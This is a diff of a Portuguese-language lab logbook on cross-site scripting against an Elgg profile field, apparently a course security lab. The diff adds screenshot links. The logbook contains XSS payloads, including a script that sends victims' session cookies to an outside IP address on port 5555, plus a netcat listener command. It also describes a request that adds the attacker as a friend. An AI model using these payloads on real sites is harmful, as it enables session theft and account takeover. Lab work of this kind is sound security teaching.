@@ -15,8 +15,13 @@
 1. Acedeu-se ao campo _Brief Description_ no perfil do utilizador, identificado como vulnerável a código malicioso.
 2. Inseriu-se o seguinte código no campo mencionado:
 `   <script>alert('XSS');</script>`
+
+![1](assets/LOGBOOK_7_images/LOGBOOK7_1.png)
+
 3. Guardaram-se as alterações no perfil e visualizou-se a página para confirmar que o código malicioso era executado ao carregar o perfil.
 4. Testou-se a execução do ataque com outro utilizador, verificando que o JavaScript também era executado ao aceder ao perfil.
+
+![2](assets/LOGBOOK_7_images/LOGBOOK7_2.png)
 
 **Conclusão**: Este teste confirmou a vulnerabilidade e demonstrou como a ausência de sanitização na entrada de dados permite a execução de scripts não autorizados.
 
@@ -26,11 +31,15 @@
 
 **Passos realizados:**
 
-
 1. Utilizou-se o mesmo campo Brief Description e alterou-se o script para:
 `<script>alert(document.cookie);</script>`
+
+![3](assets/LOGBOOK_7_images/LOGBOOK7_3.png)
+
 2. Testou-se novamente com outro utilizador a visualização do perfil.
 3. Verificou-se que a janela de alerta exibia os cookies da sessão do utilizador que visualizava o perfil.
+
+![4](assets/LOGBOOK_7_images/LOGBOOK7_4.png)
 
 **Conclusão**: Este ataque demonstrou a capacidade de expor informações sensíveis do utilizador, como cookies de sessão, que podem ser usados para comprometer a conta.
 
@@ -41,10 +50,18 @@
 **Passos realizados:**
 1. Modificou-se o script para incluir um envio automático dos cookies para um servidor de controlo (atacante).
 2. Utilizou-se o seguinte script:
-`<script>document.write('<img src="http://10.9.0.1:5555?c=' + escape(document.cookie) + '">');</script>`
+`<script>document.write('<img src="http://35.175.234.53:5555?c=' + escape(document.cookie) + '">');</script>`
+
+![5](assets/LOGBOOK_7_images/LOGBOOK7_5.png)
+
 3. Configurou-se o netcat no servidor atacante para ouvir na porta 5555, com o comando:
 `nc -lknv 5555`
+
+![6](assets/LOGBOOK_7_images/LOGBOOK7_6.png)
+
 4. Quando outro utilizador visualizou o perfil, o script enviou automaticamente os cookies da sessão para o servidor atacante.
+
+![7](assets/LOGBOOK_7_images/LOGBOOK7_7.png)
 
 **Conclusão**: Este ataque demonstrou como a execução de JavaScript malicioso pode ser usada para extrair dados críticos de utilizadores sem o seu conhecimento.
 
@@ -81,10 +98,13 @@
 
 ```
 
+![8](assets/LOGBOOK_7_images/LOGBOOK7_8.png)
+
 3. Execução do ataque:
 - Quando um utilizador visualiza o perfil, o código é executado automaticamente no browser da vítima.
 - O pedido HTTP é enviado ao servidor Elgg, adicionando-o como amigo da vítima.
 
+![9](assets/LOGBOOK_7_images/LOGBOOK7_9.png)
 
 **Respostas às perguntas**
 Questão 1: Qual o propósito das Linhas ➀ e ➁?
